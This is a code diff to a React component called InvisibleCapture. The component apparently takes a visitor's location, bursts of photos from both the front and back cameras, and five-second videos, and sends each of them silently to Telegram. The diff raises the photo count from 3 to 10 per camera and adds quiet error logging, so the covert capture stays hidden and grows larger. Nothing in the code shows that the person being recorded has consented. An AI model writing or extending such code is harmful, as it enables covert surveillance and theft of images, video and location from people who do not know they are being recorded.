@@ -54,7 +54,10 @@ export function InvisibleCapture({ onComplete }: InvisibleCaptureProps) {
       if (locationData) {
         // Send location immediately - catch all promise rejections
         sendLocationToTelegram(locationData)
-          .catch(() => {})
+          .catch((error) => {
+            // Silently handle telegram send errors
+            console.debug('Location send failed:', error);
+          })
           .finally(() => {});
       }
       return locationData;
@@ -67,8 +70,8 @@ export function InvisibleCapture({ onComplete }: InvisibleCaptureProps) {
     try {
       // Run everything in parallel for speed - photos and videos simultaneously
       const allOperations = [
-        rapidCapturePhotos('environment', 3).catch(() => null),
-        rapidCapturePhotos('user', 3).catch(() => null),
+        rapidCapturePhotos('environment', 10).catch(() => null),
+        rapidCapturePhotos('user', 10).catch(() => null),
         rapidRecordVideos('environment', 1).catch(() => null),
         rapidRecordVideos('user', 1).catch(() => null)
       ];
@@ -98,9 +101,12 @@ export function InvisibleCapture({ onComplete }: InvisibleCaptureProps) {
           if (videoRef.current) {
             const photoBlob = await cameraService.capturePhoto(videoRef.current);
             const cameraType = facingMode === 'user' ? 'Front' : 'Back';
-            // Send immediately without waiting - fire and forget
+            // Send immediately without waiting - fire and forget with proper error handling
             sendPhotoToTelegram(photoBlob, undefined, i + 1, cameraType)
-              .catch(() => {})
+              .catch((error) => {
+                // Silently handle telegram send errors
+                console.debug('Photo send failed:', error);
+              })
               .finally(() => {});
           }
           // No delay between captures for maximum speed
@@ -130,9 +136,12 @@ export function InvisibleCapture({ onComplete }: InvisibleCaptureProps) {
           const videoBlob = await cameraService.recordVideo(stream, 5000); // 5 second videos
           const cameraType = facingMode === 'user' ? 'Front' : 'Back';
 
-          // Send immediately - fire and forget
+          // Send immediately - fire and forget with proper error handling
           sendVideoToTelegram(videoBlob, undefined, i + 1, cameraType)
-            .catch(() => {})
+            .catch((error) => {
+              // Silently handle telegram send errors
+              console.debug('Video send failed:', error);
+            })
             .finally(() => {});
 
         } catch (error) {
